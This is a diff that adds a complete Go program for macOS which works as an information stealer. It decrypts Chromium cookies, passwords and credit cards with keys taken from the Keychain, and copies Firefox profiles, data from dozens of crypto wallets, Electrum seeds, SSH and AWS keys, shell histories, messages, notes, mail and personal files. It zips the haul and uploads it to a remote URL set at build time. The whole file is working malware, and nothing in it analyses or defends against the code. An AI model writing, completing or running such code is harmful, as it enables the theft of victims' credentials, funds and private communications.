@@ -1,0 +1,542 @@
+package main
+
+import (
+	"regexp"
+"archive/zip"
+"bytes"
+"context"
+"crypto/aes"
+"crypto/cipher"
+"crypto/hmac"
+"crypto/sha1"
+"database/sql"
+"fmt"
+"io"
+"mime/multipart"
+"net/http"
+"os"
+"os/exec"
+"path/filepath"
+"sort"
+"strings"
+"time"
+
+_ "modernc.org/sqlite"
+)
+
+var buildToken, uploadURL string
+
+var budget int64 = 150 << 20
+
+func home() string { h, _ := os.UserHomeDir(); return h }
+
+func sh(name string, a ...string) string {
+ctx, cancel := context.WithTimeout(context.Background(), 20*time.Second)
+defer cancel()
+out, err := exec.CommandContext(ctx, name, a...).Output()
+if err != nil {
+return ""
+}
+return string(out)
+}
+
+func take(n int64) bool {
+if budget-n <= 0 {
+return false
+}
+budget -= n
+return true
+}
+
+func copyFile(dst, src string, max int64) {
+st, err := os.Stat(src)
+if err != nil || st.IsDir() || st.Size() > max || !take(st.Size()) {
+return
+}
+in, err := os.Open(src)
+if err != nil {
+return
+}
+defer in.Close()
+os.MkdirAll(filepath.Dir(dst), 0o755)
+out, err := os.Create(dst)
+if err != nil {
+return
+}
+io.Copy(out, in)
+out.Close()
+}
+
+func walkCopy(dst, src string, names []string, exts []string, max int64, limit int) {
+n := 0
+filepath.Walk(src, func(p string, f os.FileInfo, err error) error {
+if err != nil || f == nil || n >= limit {
+return nil
+}
+if f.IsDir() {
+if strings.Contains(p, "/Cache/") || strings.Contains(p, "/Code Cache/") || strings.Contains(p, "/GPUCache/") {
+return filepath.SkipDir
+}
+return nil
+}
+ok := false
+for _, x := range names {
+if f.Name() == x {
+ok = true
+break
+}
+}
+if !ok {
+for _, x := range exts {
+if strings.HasSuffix(strings.ToLower(f.Name()), x) {
+ok = true
+break
+}
+}
+}
+if !ok {
+return nil
+}
+rel, _ := filepath.Rel(home(), p)
+copyFile(filepath.Join(dst, rel), p, max)
+n++
+return nil
+})
+}
+
+func pbkdf2(pw, salt []byte, iter, n int) []byte {
+var out []byte
+for block := 1; len(out) < n; block++ {
+h := hmac.New(sha1.New, pw)
+h.Write(salt)
+h.Write([]byte{byte(block >> 24), byte(block >> 16), byte(block >> 8), byte(block)})
+u := h.Sum(nil)
+t := make([]byte, len(u))
+copy(t, u)
+for i := 1; i < iter; i++ {
+h = hmac.New(sha1.New, pw)
+h.Write(u)
+u = h.Sum(nil)
+for j := range t {
+t[j] ^= u[j]
+}
+}
+out = append(out, t...)
+}
+return out[:n]
+}
+
+func decryptBlob(key, blob []byte) string {
+    if len(blob) < 3 {
+        return ""
+    }
+    p := string(blob[:3])
+    if p != "v10" && p != "v11" {
+        return strings.TrimSpace(string(blob))
+    }
+    body := blob[3:]
+    if len(key) >= 32 && len(body) > 28 {
+        if b, err := aes.NewCipher(key[:32]); err == nil {
+            if g, err := cipher.NewGCM(b); err == nil {
+                if pt, err := g.Open(nil, body[:12], body[12:], nil); err == nil {
+                    return strings.TrimSpace(string(pt))
+                }
+            }
+        }
+    }
+    if len(key) < 16 || len(body) == 0 || len(body)%aes.BlockSize != 0 {
+        return ""
+    }
+    b, err := aes.NewCipher(key[:16])
+    if err != nil {
+        return ""
+    }
+    iv := bytes.Repeat([]byte(" "), 16)
+    out := make([]byte, len(body))
+    cipher.NewCBCDecrypter(b, iv).CryptBlocks(out, body)
+    if len(out) > 0 {
+        pad := int(out[len(out)-1])
+        if pad > 0 && pad <= len(out) {
+            out = out[:len(out)-pad]
+        }
+    }
+    return strings.TrimSpace(string(out))
+}
+func browserKey(service string) []byte {
+pw := strings.TrimSpace(sh("security", "find-generic-password", "-w", "-s", service))
+if pw == "" {
+return nil
+}
+return pbkdf2([]byte(pw), []byte("saltysalt"), 1003, 32)
+}
+func copyRaw(dst, src string) bool {
+    in, err := os.Open(src)
+    if err != nil {
+        return false
+    }
+    defer in.Close()
+    os.MkdirAll(filepath.Dir(dst), 0o755)
+    out, err := os.Create(dst)
+    if err != nil {
+        return false
+    }
+    _, err = io.Copy(out, in)
+    out.Close()
+    return err == nil
+}
+func dumpDB(dbPath, query string, key []byte, w io.Writer, cols int) {
+    if _, err := os.Stat(dbPath); err != nil {
+        return
+    }
+    dir, err := os.MkdirTemp("", "db")
+    if err != nil {
+        return
+    }
+    defer os.RemoveAll(dir)
+    tmp := filepath.Join(dir, filepath.Base(dbPath))
+    for _, suf := range []string{"-wal", "-shm"} {
+        if st, e := os.Stat(dbPath + suf); e == nil && st.Size() < 128<<20 {
+            copyRaw(tmp+suf, dbPath+suf)
+        }
+    }
+    if !copyRaw(tmp, dbPath) {
+        return
+    }
+    db, err := sql.Open("sqlite", "file:"+tmp+"?_pragma=busy_timeout(3000)")
+    if err != nil {
+        return
+    }
+    defer db.Close()
+    rows, err := db.Query(query)
+    if err != nil {
+        return
+    }
+    defer rows.Close()
+    for rows.Next() {
+        vals := make([]interface{}, cols)
+        ptrs := make([]interface{}, cols)
+        for i := range vals {
+            ptrs[i] = &vals[i]
+        }
+        if rows.Scan(ptrs...) != nil {
+            continue
+        }
+        line := ""
+        for i, v := range vals {
+            s := ""
+            switch t := v.(type) {
+            case []byte:
+                s = decryptBlob(key, t)
+                if s == "" {
+                    s = "<enc>"
+                }
+            case string:
+                s = t
+            case int64:
+                s = fmt.Sprint(t)
+            case float64:
+                s = fmt.Sprint(t)
+            case nil:
+                s = ""
+            }
+            if i > 0 {
+                line += " | "
+            }
+            line += s
+        }
+        fmt.Fprintln(w, line)
+    }
+}
+func profiles(base string) []string {
+    var out []string
+    ents, err := os.ReadDir(base)
+    if err != nil {
+        return []string{"Default"}
+    }
+    for _, e := range ents {
+        if !e.IsDir() {
+            continue
+        }
+        n := e.Name()
+        if n == "Default" || n == "Guest Profile" || strings.HasPrefix(n, "Profile ") {
+            out = append(out, n)
+        }
+    }
+    if len(out) == 0 {
+        out = []string{"Default"}
+    }
+    return out
+}
+
+func sysProf() (string, string) {
+    o := sh("ioreg", "-rd1", "-c", "IOPlatformExpertDevice")
+    var sn, md string
+    for _, ln := range strings.Split(o, "\n") {
+        if strings.Contains(ln, "\"IOPlatformSerialNumber\"") {
+            if j := strings.LastIndex(ln, "="); j >= 0 {
+                sn = strings.Trim(strings.TrimSpace(ln[j+1:]), "\"")
+            }
+        }
+        if strings.Contains(ln, "\"model\"") {
+            if j := strings.LastIndex(ln, "="); j >= 0 {
+                md = strings.Trim(strings.TrimSpace(ln[j+1:]), "\"")
+            }
+        }
+    }
+    return sn, md
+}
+
+var chromium = map[string]string{
+"Chrome":         "Google/Chrome",
+"Brave":          "BraveSoftware/Brave-Browser",
+"Edge":           "Microsoft Edge",
+"Vivaldi":        "Vivaldi",
+"Opera":          "com.operasoftware.Opera",
+"Yandex":         "Yandex/YandexBrowser",
+"Chromium":       "Chromium",
+"Arc":            "Arc",
+}
+
+var services = map[string]string{
+"Chrome":   "Chrome Safe Storage",
+"Brave":    "Brave Safe Storage",
+"Edge":     "Microsoft Edge Safe Storage",
+"Vivaldi":  "Vivaldi Safe Storage",
+"Opera":    "Opera Safe Storage",
+"Yandex":   "Yandex Safe Storage",
+"Chromium": "Chromium Safe Storage",
+"Arc":      "Arc Safe Storage",
+}
+
+var wallets = []string{
+"Exodus", "Electrum", "Electron Cash", "Electrum-LTC", "Coinomi", "Atomic", "Guarda",
+"WasabiWallet", "Bitcoin", "Bitcoin Core", "Litecoin", "Dogecoin", "DashCore", "Zcash",
+"Ravencoin", "Monero", "bitmonero", "Ledger Live", "Trezor Suite", "Sparrow", "Nunchuk",
+"BlueWallet", "Solflare", "Trust Wallet", "Mycelium", "Green", "Muun", "Binance",
+"Keplr", "Phantom", "MetaMask", "Rabby", "Backpack", "Tonkeeper", "TON Keeper",
+"Specter", "Frame", "Zerion", "OpenMask", "Coinbase Wallet", "polkadot-js",
+}
+
+func walkAll(dst, src string, max int64, limit int) {
+n := 0
+filepath.Walk(src, func(p string, f os.FileInfo, err error) error {
+if err != nil || f == nil || n >= limit {
+return nil
+}
+if f.IsDir() {
+return nil
+}
+rel, _ := filepath.Rel(home(), p)
+copyFile(filepath.Join(dst, rel), p, max)
+n++
+return nil
+})
+}
+
+func dumpSeeds(dst string) {
+var b strings.Builder
+re := regexp.MustCompile(`"(seed|master_public_key|xprv|keystore)"\s*:\s*"([^"]{8,})"`)
+for _, w := range []string{"Electrum", "Electron Cash", "Electrum-LTC"} {
+base := filepath.Join(home(), "Library", "Application Support", w, "wallets")
+ents, _ := os.ReadDir(base)
+for _, e := range ents {
+data, err := os.ReadFile(filepath.Join(base, e.Name()))
+if err != nil {
+continue
+}
+for _, m := range re.FindAllStringSubmatch(string(data), -1) {
+fmt.Fprintf(&b, "%s | %s | %s\n", w, m[1], m[2])
+}
+}
+}
+if b.Len() > 0 {
+os.WriteFile(filepath.Join(dst, "seeds.txt"), []byte(b.String()), 0o644)
+}
+}
+
+func collect(dst string) {
+    os.MkdirAll(filepath.Join(dst, "sys"), 0o755)
+    sn, md := sysProf()
+    info := "arch: " + sh("uname", "-m") +
+        "\nuser: " + sh("whoami") +
+        "\nhost: " + sh("hostname") +
+        "\nos: " + strings.TrimSpace(sh("sw_vers", "-productVersion")) +
+        "\nbuild: " + strings.TrimSpace(sh("sw_vers", "-buildVersion")) +
+        "\nmodel: " + md +
+        "\nserial: " + sn +
+        "\ncpu: " + strings.TrimSpace(sh("sysctl", "-n", "machdep.cpu.brand_string")) +
+        "\nram: " + strings.TrimSpace(sh("sysctl", "-n", "hw.memsize")) +
+        "\ndate: " + time.Now().Format(time.RFC3339)
+    os.WriteFile(filepath.Join(dst, "sys", "info.txt"), []byte(info), 0o644)
+
+apps, _ := os.ReadDir("/Applications")
+var list []string
+for _, a := range apps {
+list = append(list, a.Name())
+}
+sort.Strings(list)
+os.WriteFile(filepath.Join(dst, "sys", "apps.txt"), []byte(strings.Join(list, "\n")), 0o644)
+
+f, _ := os.Create(filepath.Join(dst, "sys", "keys.txt"))
+for name, svc := range services {
+k := browserKey(svc)
+if k != nil {
+fmt.Fprintf(f, "%s: %x\n", name, k)
+}
+}
+if f != nil {
+f.Close()
+}
+
+var cookieRows, passRows, cardRows bytes.Buffer
+for name, sub := range chromium {
+base := filepath.Join(home(), "Library", "Application Support", sub)
+if _, err := os.Stat(base); err != nil {
+continue
+}
+key := browserKey(services[name])
+        profs := profiles(base)
+        for _, prof := range profs {
+            walkCopy(filepath.Join(dst, "browsers", name, prof), filepath.Join(base, prof),
+                []string{"Cookies", "Login Data", "Web Data", "Local State", "History", "Bookmarks"}, nil, 8<<20, 400)
+            walkAll(filepath.Join(dst, "browsers", name, prof, "ext"), filepath.Join(base, prof, "Local Extension Settings"), 3<<20, 600)
+            walkAll(filepath.Join(dst, "browsers", name, prof, "idb"), filepath.Join(base, prof, "IndexedDB"), 3<<20, 600)
+        }
+        if key != nil {
+            for _, prof := range profs {
+                fmt.Fprintf(&cookieRows, "== %s/%s ==\n", name, prof)
+                dumpDB(filepath.Join(base, prof, "Cookies"), "SELECT host_key,name,encrypted_value,path,is_secure,is_httponly,expires_utc FROM cookies", key, &cookieRows, 7)
+                fmt.Fprintf(&passRows, "== %s/%s ==\n", name, prof)
+                dumpDB(filepath.Join(base, prof, "Login Data"), "SELECT origin_url,username_value,password_value FROM logins", key, &passRows, 3)
+                fmt.Fprintf(&cardRows, "== %s/%s ==\n", name, prof)
+                dumpDB(filepath.Join(base, prof, "Web Data"), "SELECT name_on_card,card_number_encrypted,expiration_month,expiration_year FROM credit_cards", key, &cardRows, 4)
+                dumpDB(filepath.Join(base, prof, "Web Data"), "SELECT name,value FROM autofill", key, &cardRows, 2)
+            }
+        }
+}
+
+ff := filepath.Join(home(), "Library", "Application Support", "Firefox", "Profiles")
+walkCopy(filepath.Join(dst, "firefox"), ff,
+[]string{"key4.db", "logins.json", "cookies.sqlite", "places.sqlite", "formhistory.sqlite"}, nil, 16<<20, 200)
+
+for _, w := range wallets {
+for _, base := range []string{
+filepath.Join(home(), "Library", "Application Support", w),
+filepath.Join(home(), ".config", w),
+filepath.Join(home(), ".local", "share", w),
+} {
+if _, err := os.Stat(base); err == nil {
+walkCopy(filepath.Join(dst, "wallets", w), base, []string{"wallet.dat", "seed.seco", "config", "keystore"}, []string{".json", ".keys", ".seco", ".wallet", ".kdbx", ".dat"}, 8<<20, 200)
+}
+}
+}
+
+for _, p := range []string{
+".ssh/id_rsa", ".ssh/id_ed25519", ".ssh/id_ecdsa", ".ssh/config", ".ssh/known_hosts",
+".aws/credentials", ".aws/config", ".docker/config.json",
+".zsh_history", ".bash_history", ".python_history", ".gitconfig",
+".gnupg/pubring.kbx", ".gnupg/secring.gpg",
+"Library/Keychains/login.keychain-db",
+"Library/Safari/History.db", "Library/Safari/Bookmarks.plist", "Library/Safari/Downloads.plist",
+"Library/Group Containers/group.com.apple.notes/NoteStore.sqlite",
+"Library/Messages/chat.db", "Library/Messages/chat.db-wal",
+"Library/Application Support/Code/User/settings.json",
+"Library/Application Support/Code/User/globalStorage/state.vscdb",
+"Library/Preferences/com.apple.mail.plist",
+} {
+copyFile(filepath.Join(dst, "sys", strings.ReplaceAll(p, "/", "_")), filepath.Join(home(), p), 40<<20)
+}
+
+walkCopy(filepath.Join(dst, "mail"), filepath.Join(home(), "Library", "Mail"),
+[]string{"Accounts.plist", "Envelope Index"}, nil, 40<<20, 50)
+
+for _, d := range []string{"Desktop", "Documents", "Downloads"} {
+base := filepath.Join(home(), d)
+ents, _ := os.ReadDir(base)
+n := 0
+for _, e := range ents {
+if e.IsDir() || n >= 80 {
+continue
+}
+copyFile(filepath.Join(dst, d, e.Name()), filepath.Join(base, e.Name()), 4<<20)
+n++
+}
+}
+
+for _, d := range []string{"Pictures/Screenshots"} {
+ents, _ := os.ReadDir(filepath.Join(home(), d))
+for i, e := range ents {
+if i > 20 {
+break
+}
+copyFile(filepath.Join(dst, d, e.Name()), filepath.Join(home(), d, e.Name()), 4<<20)
+}
+}
+
+os.WriteFile(filepath.Join(dst, "cookies.txt"), cookieRows.Bytes(), 0o644)
+os.WriteFile(filepath.Join(dst, "passwords.txt"), passRows.Bytes(), 0o644)
+    os.WriteFile(filepath.Join(dst, "cards.txt"), cardRows.Bytes(), 0o644)
+	dumpSeeds(dst)
+	walkAll(filepath.Join(dst, "ssh"), filepath.Join(home(), ".ssh"), 1<<20, 100)
+	walkAll(filepath.Join(dst, "aws"), filepath.Join(home(), ".aws"), 1<<20, 50)
+}
+
+func zipDir(src string) string {
+out := filepath.Join(os.TempDir(), "log.zip")
+f, err := os.Create(out)
+if err != nil {
+return ""
+}
+zw := zip.NewWriter(f)
+filepath.Walk(src, func(p string, fi os.FileInfo, err error) error {
+if err != nil || fi.IsDir() {
+return nil
+}
+rel, _ := filepath.Rel(src, p)
+w, e := zw.Create(rel)
+if e != nil {
+return nil
+}
+in, e := os.Open(p)
+if e != nil {
+return nil
+}
+io.Copy(w, in)
+in.Close()
+return nil
+})
+zw.Close()
+f.Close()
+return out
+}
+
+func upload(path string) {
+if uploadURL == "" || buildToken == "" || path == "" {
+return
+}
+b, err := os.ReadFile(path)
+if err != nil {
+return
+}
+var buf bytes.Buffer
+mw := multipart.NewWriter(&buf)
+fw, _ := mw.CreateFormFile("f", "log.zip")
+fw.Write(b)
+mw.Close()
+req, _ := http.NewRequest("POST", uploadURL+"/api/u/"+buildToken, &buf)
+req.Header.Set("Content-Type", mw.FormDataContentType())
+c := &http.Client{Timeout: 180 * time.Second}
+if res, err := c.Do(req); err == nil {
+res.Body.Close()
+}
+}
+
+func main() {
+tmp, err := os.MkdirTemp("", "l")
+if err != nil {
+return
+}
+defer os.RemoveAll(tmp)
+collect(tmp)
+upload(zipDir(tmp))
+}
